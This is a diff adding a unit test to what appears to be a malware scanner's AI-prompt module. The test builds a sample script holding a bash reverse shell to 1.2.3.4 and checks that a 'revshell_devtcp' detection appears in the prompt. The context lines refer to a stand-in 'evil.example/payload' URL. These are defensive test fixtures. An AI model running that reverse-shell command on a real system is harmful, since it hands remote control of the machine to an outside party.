@@ -157,6 +157,13 @@ class AITests(unittest.TestCase):
         self.assertIn("http://evil.example/payload", excerpt)
         self.assertNotIn("\x00", excerpt)
 
+    def test_chat_prompt_needs_no_key(self):
+        res = self.sample("a.sh", J(["#!/bin/bash\n", "bash -i >& ", "/dev/tcp/1.2.3.4/9 0>&1\n"]).encode())
+        text = ai.chat_prompt(res)
+        self.assertTrue(text.startswith("I ran a malware scanner"))
+        self.assertIn("revshell_devtcp", text)
+        self.assertIn("/dev/tcp/", text)
+
     def test_unparseable_answer_still_shown(self):
         res = self.sample("a.sh", b"#!/bin/sh\necho hi\n")
         with mock.patch.object(ai, "_post", return_value={"content": [{"type": "text", "text": "Not JSON, sorry."}]}):
